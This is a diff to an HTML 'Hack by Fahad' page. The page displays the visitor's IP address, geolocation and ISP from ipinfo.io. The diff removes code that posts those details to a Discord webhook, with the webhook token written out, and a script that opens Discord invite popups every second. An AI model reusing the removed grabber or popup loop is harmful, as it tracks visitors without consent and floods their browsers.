@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>5 1 1</title>
+<title>5 1 5</title>
 <style>
     body {
         margin: 0;
@@ -83,7 +83,6 @@
         display: block; /* ضمان أن الصورة ستكون في منتصف الصفحة */
     }
 
-    /* الهاشمي" */
     .text {
         margin-top: 20px;
         font-size: 3em;
@@ -148,7 +147,7 @@
 </video>
 
 <!-- نص فوق الفيديو الأول -->
-<div class="video-text"> 5 1 1 </div>
+<div class="video-text"> 5 1 5 </div>
 
 <!-- محتوى الصفحة الثانية -->
 <div class="content">
@@ -157,13 +156,7 @@
         Your browser does not support the video tag.
     </video>
 
-    <!-- صورة بدون تأثيرات -->
-    <div class="image-container">
-        <img src="https://cdn.discordapp.com/icons/1311695239735414896/7465604e352b60ff099fb145d6a806bb.webp?size=1024&format=webp" alt="">
-    </div>
-
-    <!-- نص "discord.gg/oky" -->
-    <div class="text">discord.gg/oky</div>
+    <!-- تم إزالة أي محتوى متعلق بـ Discord (صورة/روابط/فتح نوافذ/ويب هوك) -->
 
     <!-- معلومات الIP مع البورت -->
     <div class="info" id="ip-info">Loading IP Info...</div>
@@ -172,11 +165,12 @@
     <div class="marquee-container">
         <div class="marquee">
             <span>
-                 5 1 1 .gg/oky
+                 5 1 5
             </span>
         </div>
     </div>
 
+</div>
 
 <script>
     // الانتقال من الفيديو إلى المحتوى الثاني عند انتهائه
@@ -186,11 +180,11 @@
     video.onended = function() {
         content.style.display = 'flex'; // عرض المحتوى الثاني
         video.style.display = 'none'; // إخفاء الفيديو
-        document.getElementById('background-audio').play()
-            .catch(() => console.log("يجب تفعيل الصوت يدويًا"));
+        const audioEl = document.getElementById('background-audio');
+        if (audioEl) audioEl.play().catch(() => console.log("يجب تفعيل الصوت يدويًا"));
     };
 
-    // Fetch IP information without API token
+    // Fetch IP information without API token (no Discord webhook)
     fetch('https://ipinfo.io/json')
         .then(response => response.json())
         .then(data => {
@@ -200,50 +194,9 @@
             const port = window.location.port || (location.protocol === 'https:' ? '443' : '80');
 
             const infoDiv = document.getElementById('ip-info');
-            infoDiv.innerHTML = ` Hack by Fahad
-<strong>IP:</strong><span>"${ip}"</span><br>
-<strong>Port:</strong><span style="color: #ffd700">${port}</span><br>
-<strong>City:</strong><span>"${city}"</span><br>
-<strong>Region:</strong><span>"${region}"</span><br>
-<strong>Country:</strong><span>"${country}"</span><br>
-<strong>Location:</strong><span>"${loc}"</span><br>
-<strong>ISP:</strong><span>"${org}"</span><br>
-<strong>Timezone:</strong><span>"${timezone}"</span>`;
-
-            const dateTime = new Date().toLocaleString();
-            const webhookUrl = 'https://discord.com/api/webhooks/1351172060248019066/7xfV1QVOYKzmxhM8tBKK5VwXJpsHnFS-6HysAx1YUHnm8Ksjr7W8SmlwysjaU3lypP0O';
-            
-            fetch(webhookUrl, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    content: `⚠️ **5 1 5** ⚠️\n\n` +
-                             `**IP:** \`${ip}\`\n` +
-                             `**Port:** \`${port}\`\n` +
-                             `**Location:** ${country} - ${city}\n` +
-                             `**Coordinates:** ${loc}\n` +
-                             `**ISP:** ${org}\n` +
-                             `**Time:** ${dateTime}`
-                })
-            });
+            infoDiv.innerHTML = `Hack by Fahad\n<strong>IP:</strong><span>"${ip}"</span><br>\n<strong>Port:</strong><span style="color: #ffd700">${port}</span><br>\n<strong>City:</strong><span>"${city}"</span><br>\n<strong>Region:</strong><span>"${region}"</span><br>\n<strong>Country:</strong><span>"${country}"</span><br>\n<strong>Location:</strong><span>"${loc}"</span><br>\n<strong>ISP:</strong><span>"${org}"</span><br>\n<strong>Timezone:</strong><span>"${timezone}"</span>`;
         });
 </script>
 
-<!-- فتح نوافذ Discord تلقائيًا -->
-<script>
-    // الرابط الذي تريد فتحه
-    const linkToOpen = "https://discord.gg/oky";
-
-    // فتح نافذتين تلقائيًا كل 1 ثوانٍ
-    setInterval(() => {
-        // فتح النافذة الأولى
-        window.open(linkToOpen, '_blank');
-        
-        // الانتظار لفترة قصيرة (500 ميلي ثانية) قبل فتح النافذة الثانية
-        setTimeout(() => {
-            window.open(linkToOpen, '_blank');
-        }, 500); // 500 ميلي ثانية = 0.5 ثانية
-    }, 1000); // 4000 ميلي ثانية = 4 ثوانٍ
-</script>
 </body>
 </html>
